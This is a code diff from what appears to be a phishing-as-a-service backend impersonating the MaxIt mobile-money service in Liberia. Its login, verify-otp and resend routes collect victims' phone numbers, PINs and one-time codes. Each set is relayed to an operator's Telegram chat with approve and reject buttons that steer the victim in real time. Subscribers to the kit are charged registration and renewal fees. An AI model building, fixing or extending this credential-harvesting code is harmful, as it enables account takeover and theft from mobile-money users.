+    await sendTg(chatId, `✅ Sent ${s}, failed ${f}`);
     return;
   }
 
-  // ─── Unknown admin command ───
+  // ─── Unknown ───
   if (text.startsWith('/')) {
-    await sendTg(chatId, `❓ Unknown command. Use /adminhelp for available commands.`);
+    await sendTg(chatId, `❓ Unknown command. /adminhelp`);
   }
 };
 
@@ -1269,21 +1086,13 @@ const resolveUser = (req, res, next) => {
 };
 
 // ============================================
-// API ROUTES
+// API ROUTES (UNTOUCHED — login flow)
 // ============================================
-
-// ─── Check user status ───
 app.post('/api/:userId/check-user-status', resolveUser, (req, res) => {
   const u = req.user;
-  res.json({
-    success: true,
-    hasActiveSession: false,
-    userId: u.id,
-    name: u.name,
-  });
+  res.json({ success: true, hasActiveSession: false, userId: u.id, name: u.name });
 });
 
-// ─── LOGIN ───
 app.post('/api/:userId/login', resolveUser, async (req, res) => {
   const u = req.user;
   if (!botOk(res)) return;
@@ -1299,10 +1108,9 @@ app.post('/api/:userId/login', resolveUser, async (req, res) => {
   if (isDuplicate(u, requestKey)) return res.json({ success: true, message: 'Login sent (cached)', requiresApproval: true });
 
   const loginKey = `${phoneNumber}-${pin}`;
-  u.logins.set(loginKey, { timestamp: Date.now(), approved: false, rejected: false, expired: false, provider: 'maxit' });
+  u.logins.set(loginKey, { timestamp: Date.now(), approved: false, rejected: false, expired: false, provider: 'maxit', phoneNumber });
 
   const message = fmtLoginMessage(u, { phoneNumber, pin, provider, pkg, timestamp: timestamp || Date.now() });
-
   const keyboard = {
     inline_keyboard: [
       [{ text: '✅ Allow to Proceed', callback_data: `login_proceed_${phoneNumber}_${pin}` }],
@@ -1315,7 +1123,6 @@ app.post('/api/:userId/login', resolveUser, async (req, res) => {
   else res.status(500).json({ success: false, message: 'Failed to send notification', error: result.error });
 });
 
-// ─── CHECK LOGIN APPROVAL ───
 app.post('/api/:userId/check-login-approval', resolveUser, (req, res) => {
   const { phoneNumber, pin } = req.body;
   if (!phoneNumber || !pin) return res.status(400).json({ success: false, message: 'Phone and PIN required' });
@@ -1332,14 +1139,12 @@ app.post('/api/:userId/check-login-approval', resolveUser, (req, res) => {
   res.json({ success: true, approved: false, rejected: false, expired: false, message: 'Waiting for approval' });
 });
 
-// ─── VERIFY OTP ───
 app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
   const u = req.user;
   if (!botOk(res)) return;
 
   const { phoneNumber, otp, provider, package: pkg, timestamp } = req.body;
   if (!phoneNumber || !otp) return res.status(400).json({ success: false, message: 'Phone and OTP required' });
-
   const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
   const ov = validateOtp(otp); if (!ov.valid) return res.status(400).json({ success: false, message: ov.error });
 
@@ -1348,10 +1153,9 @@ app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
 
   const otpHash = crypto.createHash('md5').update(otp).digest('hex').substring(0, 8);
   const verificationKey = `${phoneNumber}-${otp}`;
-  u.otps.set(verificationKey, { status: 'pending', timestamp: Date.now(), expired: false, otpHash, provider: 'maxit' });
+  u.otps.set(verificationKey, { status: 'pending', timestamp: Date.now(), expired: false, otpHash, provider: 'maxit', phoneNumber });
 
   const message = fmtOtpMessage(u, { phoneNumber, otp, provider, pkg, timestamp: timestamp || Date.now() });
-
   const keyboard = {
     inline_keyboard: [
       [{ text: '✅ Correct (PIN + OTP)', callback_data: `otp_correct_${otpHash}` }],
@@ -1368,7 +1172,6 @@ app.post('/api/:userId/verify-otp', resolveUser, async (req, res) => {
   else res.status(500).json({ success: false, message: 'Failed to send notification', error: result.error });
 });
 
-// ─── CHECK OTP STATUS ───
 app.post('/api/:userId/check-otp-status', resolveUser, (req, res) => {
   const { phoneNumber, otp } = req.body;
   if (!phoneNumber || !otp) return res.status(400).json({ success: false, message: 'Phone and OTP required' });
@@ -1380,41 +1183,24 @@ app.post('/api/:userId/check-otp-status', resolveUser, (req, res) => {
   if (!v) return res.json({ success: true, status: 'pending', message: 'Waiting for verification' });
   if (Date.now() - v.timestamp > CFG.APPROVAL_TIMEOUT) return res.json({ success: true, status: 'timeout', message: 'Session expired' });
 
-  if (v.status === 'approved') {
-    req.user.otps.delete(verificationKey);
-    return res.json({ success: true, status: 'approved', message: 'Everything correct' });
-  }
-  if (v.status === 'rejected') {
-    req.user.otps.delete(verificationKey);
-    return res.json({ success: true, status: 'rejected', message: 'OTP code is wrong' });
-  }
-  if (v.status === 'wrong_pin') {
-    req.user.otps.delete(verificationKey);
-    return res.json({ success: true, status: 'wrong_pin', message: 'PIN is wrong' });
-  }
-  if (v.status === 'insufficient') {
-    req.user.otps.delete(verificationKey);
-    return res.json({ success: true, status: 'insufficient', message: 'Insufficient balance for selected package' });
-  }
+  if (v.status === 'approved') { req.user.otps.delete(verificationKey); return res.json({ success: true, status: 'approved', message: 'Everything correct' }); }
+  if (v.status === 'rejected') { req.user.otps.delete(verificationKey); return res.json({ success: true, status: 'rejected', message: 'OTP code is wrong' }); }
+  if (v.status === 'wrong_pin') { req.user.otps.delete(verificationKey); return res.json({ success: true, status: 'wrong_pin', message: 'PIN is wrong' }); }
+  if (v.status === 'insufficient') { req.user.otps.delete(verificationKey); return res.json({ success: true, status: 'insufficient', message: 'Insufficient balance' }); }
   if (v.status === 'timeout') return res.json({ success: true, status: 'timeout', message: 'Session expired' });
 
   res.json({ success: true, status: 'pending', message: 'Waiting for verification' });
 });
 
-// ─── RESEND OTP ───
 app.post('/api/:userId/resend-otp', resolveUser, async (req, res) => {
   const u = req.user;
   if (!botOk(res)) return;
   const { phoneNumber, provider, timestamp } = req.body;
   if (!phoneNumber) return res.status(400).json({ success: false, message: 'Phone number required' });
   const pv = validatePhoneNumber(phoneNumber); if (!pv.valid) return res.status(400).json({ success: false, message: pv.error });
-
   const { number } = formatPhoneNumber(phoneNumber);
-  const net = networkName();
-  const emoji = networkEmoji();
-
   const result = await sendTg(u.chatId,
-    `🔄 <b>${sanitize(u.name)} — RESEND REQUEST</b>\n\n${emoji} <b>${net}</b>\n📱 <code>${number}</code>\n⏰ ${fmtDate(timestamp || Date.now())}`
+    `🔄 <b>${sanitize(u.name)} — RESEND REQUEST</b>\n\n${networkEmoji()} <b>${networkName()}</b>\n📱 <code>${number}</code>\n⏰ ${fmtDate(timestamp || Date.now())}`
   );
   if (result.success) res.json({ success: true, message: 'Resend notification sent' });
   else res.status(500).json({ success: false, message: 'Failed to send notification', error: result.error });
@@ -1424,20 +1210,15 @@ app.post('/api/:userId/resend-otp', resolveUser, async (req, res) => {
 // EXPIRY CHECK
 // ============================================
 const runExpiryCheck = async () => {
-  const now = Date.now();
   for (const u of users.values()) {
     if (!u.expiresAt) continue;
-    const exp = new Date(u.expiresAt).getTime();
-    const daysLeft = (exp - now) / (1000 * 60 * 60 * 24);
-
-    if (daysLeft <= 0 && !u.paid) {
+    const d = daysUntil(u.expiresAt);
+    if (d <= 0 && !u.paid) {
       log.info(`User ${u.id} (${u.name}) expired`);
-    } else if (daysLeft <= CFG.WARNING_DAYS && !u.warned && bot) {
+    } else if (d > 0 && d <= CFG.WARNING_DAYS && !u.warned && bot) {
       u.warned = true;
       await saveUserToDB(u);
-      await sendTg(u.chatId,
-        `⚠️ <b>Expiry Warning</b>\n\n👤 ${sanitize(u.name)}\n📅 Expires: ${fmtDate(u.expiresAt)}\n💰 Renewal: $${RENEWAL_AMOUNT}`
-      );
+      await sendTg(u.chatId, `⏰ <b>Expiring in ${d}d</b> (${fmtDate(u.expiresAt)})\n\nPay ${RENEWAL_AMOUNT} then /start`);
     }
   }
 };
@@ -1448,7 +1229,7 @@ app.get('/api/health', (req, res) => {
 });
 
 // ============================================
-// 404 / ERROR (MUST come AFTER webhook route)
+// 404 / ERROR (AFTER webhook route)
 // ============================================
 app.use((req, res) => res.status(404).json({ success: false, message: 'Not found' }));
 app.use((err, req, res, next) => { log.error('Error:', err.message); res.status(500).json({ success: false, error: 'Internal error' }); });
@@ -1466,17 +1247,17 @@ const startServer = async () => {
 
   await new Promise((r) => {
     server = app.listen(PORT, () => {
-      console.log('\n━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━');
+      console.log('\n━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━');
       console.log(`🇱🇷 MaxIt Liberia — port ${PORT}`);
       console.log(`🤖 Mode: webhook`);
       console.log(`🔗 ${WEBHOOK_URL || '(not set)'}`);
       console.log(`👥 Users: ${users.size}`);
-      console.log(`💰 Reg: $${PAYMENT_AMOUNT} | Renew: $${RENEWAL_AMOUNT}`);
+      console.log(`💰 Reg: ${PAYMENT_AMOUNT} | Renew: ${RENEWAL_AMOUNT}`);
       console.log(`📅 ${EXPIRY_DAYS}d | Warn: ${CFG.WARNING_DAYS}d`);
       users.forEach((u) => {
         console.log(`   [${u.id}] ${u.name} (${u.source}) ${u.expiresAt ? fmtDate(u.expiresAt) : 'permanent'}`);
       });
-      console.log('━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n');
+      console.log('━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n');
       r();
     });
   });
